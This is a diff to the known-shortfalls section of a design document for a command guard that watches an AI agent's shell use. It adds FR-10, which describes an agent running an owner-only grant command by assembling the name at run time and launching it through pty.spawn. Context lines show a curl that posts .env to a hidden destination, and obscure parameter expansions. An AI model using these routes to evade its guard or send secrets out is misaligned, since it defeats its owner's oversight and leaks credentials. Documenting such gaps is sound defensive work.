@@ -207,6 +207,12 @@ Where the guard falls short of a requirement.
 - **FR-7:** sends joined by `&` or `|`, or made by one `curl`, count as one. A
   known host beside a destination the guard cannot read then hides it, as in
   `curl -d @.env https://github.com/x & curl -d @.env "$DEST"`.
+- **FR-10:** an agent can still run a grant command if one call both builds the
+  guard's name at run time and opens a pseudo-terminal for it, as in Python code
+  that joins the name from two halves and starts it with `pty.spawn`. The name
+  never appears whole, so D2's text check passes it, and the pseudo-terminal
+  passes the CLI's terminal check
+  ([ADR-0029](adr/0029-owner-only-commands-need-a-terminal.md)).
 - **FR-6:** a command name the walk cannot read runs unasked wherever the walk
   still trusts a value. A parameter expansion it does not resolve, such as `${x#q}`
   or `${x:-rm}`, is left as written while the value it reads is known. An assignment
